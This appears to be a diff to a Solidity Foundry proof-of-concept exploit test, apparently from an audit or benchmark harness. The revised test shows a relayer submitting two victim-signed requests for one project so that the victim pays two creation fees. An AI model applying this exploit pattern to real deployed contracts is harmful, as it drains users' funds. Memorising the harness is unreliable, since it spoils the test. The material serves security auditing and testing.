@@ -3,61 +3,55 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L03_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xBEEF);
-    address constant ATTACKER = address(0xCAFE);
-    uint256 constant FEE = 100 ether;
-
     function exploit() internal override {
-        bytes32 pid = keccak256("project-l03");
-
-        _setup();
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+        _impact("cond_specific_timing", 1);
 
-        bytes32 req1 = _create(VICTIM, pid, "https://a");
-        (bool ok2, bytes32 req2) = _tryCreate(VICTIM, pid, "https://b");
+        address user = vm.addr(0xA11CE);
+        address relayer = address(0xBEEF);
 
-        assertTrue(ok2, "second createAgentWithToken reverted; overwrite impossible");
-        assertTrue(req1 != req2, "request IDs must differ");
-        assertEq(mockToken.balanceOf(VICTIM), 800 ether, "victim should have paid two create fees");
-        _assertOverwritten(pid, req2);
+        _setup(user);
+
+        _victim(user);
+        _attacker(relayer);
+        _protocol(blueprint.feeCollectionWalletAddress());
+
+        bytes32 pid = keccak256("proj-l03");
+        string memory proposal = "base64Proposal";
+        string memory url1 = "https://server1";
+        string memory url2 = "https://server2";
+
+        bytes memory sig1 = _sign(pid, proposal, url1);
+        bytes memory sig2 = _sign(pid, proposal, url2);
+
+        vm.prank(relayer);
+        bytes32 req1 = blueprint.createAgentWithTokenWithSig(pid, proposal, address(0), url1, address(mockToken), sig1);
+
+        vm.prank(relayer);
+        (bool ok2,) = address(blueprint).call(
+            abi.encodeWithSelector(
+                bytes4(keccak256("createAgentWithTokenWithSig(bytes32,string,address,string,address,bytes)")),
+                pid, proposal, address(0), url2, address(mockToken), sig2
+            )
+        );
+        assertTrue(ok2, "second signed fee-bearing request reverted/lost");
+
+        assertTrue(req1 != bytes32(0), "first request missing");
+        assertEq(mockToken.balanceOf(blueprint.feeCollectionWalletAddress()), 200e18, "both fees should be paid");
     }
 
-    function _setup() private {
+    function _setup(address user) private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), FEE);
-
-        mockToken.mint(VICTIM, 1000 ether);
-        vm.prank(VICTIM);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(user, 1000e18);
+        vm.prank(user);
         mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _create(address user, bytes32 pid, string memory url) private returns (bytes32) {
-        vm.prank(user);
-        return blueprint.createAgentWithToken(pid, "proposal", address(0), url, address(mockToken));
-    }
-
-    function _tryCreate(address user, bytes32 pid, string memory url) private returns (bool, bytes32) {
-        vm.prank(user);
-        (bool ok, bytes memory ret) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "createAgentWithToken(bytes32,string,address,string,address)",
-                pid,
-                "proposal",
-                address(0),
-                url,
-                address(mockToken)
-            )
-        );
-        if (!ok) return (false, bytes32(0));
-        return (true, abi.decode(ret, (bytes32)));
-    }
-
-    function _assertOverwritten(bytes32 pid, bytes32 req2) private {
-        (,, bytes32[] memory list) = blueprint.getProjectInfo(pid);
-        assertEq(list.length, 1, "project should have one deployment id");
-        assertEq(list[0], req2, "project deployment list overwritten by second request");
+    function _sign(bytes32 pid, string memory proposal, string memory url) private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        return abi.encodePacked(r, s, v);
     }
 }
